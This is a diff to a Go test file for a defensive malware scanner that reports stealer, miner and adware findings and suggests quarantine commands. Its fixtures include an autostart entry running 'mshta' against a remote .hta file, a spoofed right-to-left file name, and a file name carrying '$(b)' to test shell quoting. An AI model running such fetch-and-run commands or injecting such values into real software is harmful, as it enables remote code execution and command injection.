@@ -26,6 +26,14 @@ func guardRunner(c *Computer) func(args ...string) (int, string, string) {
 	}
 }
 
+// homeOfTest is the home of somebody on this system. Oopsdex doesn't move a file with a path of another system.
+func homeOfTest() string {
+	if runtime.GOOS == "windows" {
+		return `C:\Users\sara`
+	}
+	return "/home/sara"
+}
+
 func hasAll(t *testing.T, what string, code, wantCode int, out string, wants ...string) {
 	t.Helper()
 	if code != wantCode {
@@ -39,12 +47,13 @@ func hasAll(t *testing.T, what string, code, wantCode int, out string, wants ...
 }
 
 func TestGuardScan(t *testing.T) {
-	data := t.TempDir()
+	data, home := t.TempDir(), homeOfTest()
+	downloads := filepath.Join(home, "Downloads")
 	var report guard.Report
 	var problem error
 	asked := "nothing"
-	computer := &Computer{Data: data, Known: filepath.Join(data, "guard.json"), Home: "/home/sara", Scan: func(_ context.Context, place string, o guard.ScanOptions) (guard.Report, error) {
-		if len(o.Families) == 0 || len(o.Signs) == 0 || o.Known == nil || o.Home != "/home/sara" || o.Progress != nil {
+	computer := &Computer{Data: data, Known: filepath.Join(data, "guard.json"), Home: home, Scan: func(_ context.Context, place string, o guard.ScanOptions) (guard.Report, error) {
+		if len(o.Families) == 0 || len(o.Signs) == 0 || o.Known == nil || o.Home != home || o.Progress != nil {
 			t.Errorf("wrong options: %+v", o)
 		}
 		asked = place
@@ -54,9 +63,9 @@ func TestGuardScan(t *testing.T) {
 
 	token := "ghp_" + strings.Repeat("a1B2", 9)
 	clam := guard.Scan{By: "ClamAV", Looked: true}
-	malware := guard.Program{File: "/home/sara/Downloads/invoice\u202efdp.exe", Name: "invoice\u202efdp.exe", SHA256: "ab", Scan: guard.Scan{By: "ClamAV", Looked: true, Found: true,
+	malware := guard.Program{File: filepath.Join(downloads, "invoice\u202efdp.exe"), Name: "invoice\u202efdp.exe", SHA256: "ab", Scan: guard.Scan{By: "ClamAV", Looked: true, Found: true,
 		Threats: []guard.Threat{{Name: "Win.Infostealer.Lumma-1", Family: &handbook.Family{ID: "malware/stealer/lumma-stealer", Title: "Lumma Stealer", About: "Steals passwords."}}}}}
-	tool := guard.Program{File: "/home/sara/Downloads/tool.exe", Name: "tool.exe", Scan: clam, Warnings: []guard.Warning{{ID: "unsigned-download", Title: "Nobody signed this download", Why: "x"}}}
+	tool := guard.Program{File: filepath.Join(downloads, "tool.exe"), Name: "tool.exe", Scan: clam, Warnings: []guard.Warning{{ID: "unsigned-download", Title: "Nobody signed this download", Why: "x"}}}
 	start := guard.Start{Name: "Update", Command: "mshta https://203.0.113.24/a.hta --token=" + token, From: "HKCU"}
 	report = guard.Report{Antivirus: "ClamAV", Started: time.Now(), Ended: time.Now(), Known: 1,
 		Parts: []guard.Part{
@@ -74,7 +83,7 @@ func TestGuardScan(t *testing.T) {
 
 	code, out, errOut := run("--scan")
 	hasAll(t, "a quick scan", code, exitProblem, out, "Starts by itself  14 programs, 1 to look at\n", "Downloads         366 files, 1 with malware, 1 to look at, 5 not scanned\n",
-		"ClamAV warns about 1 file.", "! Lumma Stealer is in your downloads\n     /home/sara/Downloads/invoice?fdp.exe\n     Win.Infostealer.Lumma-1, which is Lumma Stealer: Steals passwords.",
+		"ClamAV warns about 1 file.", "! Lumma Stealer is in your downloads\n     "+filepath.Join(downloads, "invoice?fdp.exe")+"\n     Win.Infostealer.Lumma-1, which is Lumma Stealer: Steals passwords.",
 		"1. Don't open it. Move it into the quarantine", "The name of this file has hidden signs", `oopsdex guard --quarantine "the new path"`,
 		"If you opened invoice?fdp.exe already, this shows what to do now, step by step:\n     oopsdex guard --opened stealer\n", "! Update starts by itself from an unusual place", "Started by HKCU", "Strange.",
 		"Nobody signed 1 program from the internet", "free.theme 0.0.1 (VS Code)", "Nobody knows whether there is malware here:\n   Starts by itself: these need an administrator.\n     HKLM\n   Downloads, 5 files: This is only in the cloud.\n     /a\n     /b\n     /c?\n     and 2 more\n",
@@ -128,12 +137,12 @@ func TestGuardScan(t *testing.T) {
 	}
 
 	// Malware that runs: nobody has to ask whether somebody opened it.
-	running := guard.Program{File: "/home/sara/a $(b)", Name: "a $(b)", SHA256: "ab", Scan: guard.Scan{By: "ClamAV", Looked: true, Found: true, Threats: []guard.Threat{{Name: "Win.Coinminer.Generic-7151250-0"}}}}
+	running := guard.Program{File: filepath.Join(home, "a $(b)"), Name: "a $(b)", SHA256: "ab", Scan: guard.Scan{By: "ClamAV", Looked: true, Found: true, Threats: []guard.Threat{{Name: "Win.Coinminer.Generic-7151250-0"}}}}
 	report = guard.Report{Antivirus: "ClamAV", Parts: []guard.Part{{ID: guard.PartRunning, Total: 2, Done: 2, Ready: true, Malware: 1}},
 		Findings: []guard.Found{{Parts: []guard.PartID{guard.PartRunning}, Program: &running}, {Parts: []guard.PartID{guard.PartDownloads}, Program: &malware}}}
 	code, out, _ = run("--scan")
 	hasAll(t, "it runs", code, exitProblem, out, "Somebody opened a $(b) already: it runs, or it starts by itself.\n\n     1. Take this computer offline now", "What to do after a miner ran", "oopsdex guard --opened stealer\n")
-	if runtime.GOOS != "windows" && !strings.Contains(out, "oopsdex guard --quarantine '/home/sara/a $(b)'\n") {
+	if !strings.Contains(out, "oopsdex guard --quarantine '"+running.File+"'\n") {
 		t.Errorf("a terminal would read the name as a command:\n%s", out)
 	}
 	guide, move := strings.Index(out, "What to do after a miner ran"), strings.Index(out, "oopsdex guard --quarantine")
@@ -145,7 +154,7 @@ func TestGuardScan(t *testing.T) {
 	}
 
 	// These aren't malware, so nobody has to change passwords.
-	adware := guard.Program{File: "/home/sara/ads.exe", Name: "ads.exe", SHA256: "ab", Scan: guard.Scan{By: "ClamAV", Looked: true, Found: true, Threats: []guard.Threat{{Name: "Win.Adware.Zzunknown-1"}}}}
+	adware := guard.Program{File: filepath.Join(home, "ads.exe"), Name: "ads.exe", SHA256: "ab", Scan: guard.Scan{By: "ClamAV", Looked: true, Found: true, Threats: []guard.Threat{{Name: "Win.Adware.Zzunknown-1"}}}}
 	report = guard.Report{Antivirus: "ClamAV", Parts: []guard.Part{{ID: guard.PartDownloads, Total: 1, Done: 1, Scanned: 1, Ready: true, Mild: 1}}, Findings: []guard.Found{{Parts: []guard.PartID{guard.PartDownloads}, Program: &adware}}}
 	code, out, _ = run("--scan")
 	hasAll(t, "adware", code, exitProblem, out, "! An unwanted program is in your downloads", "That isn't malware", "oopsdex guard --quarantine")
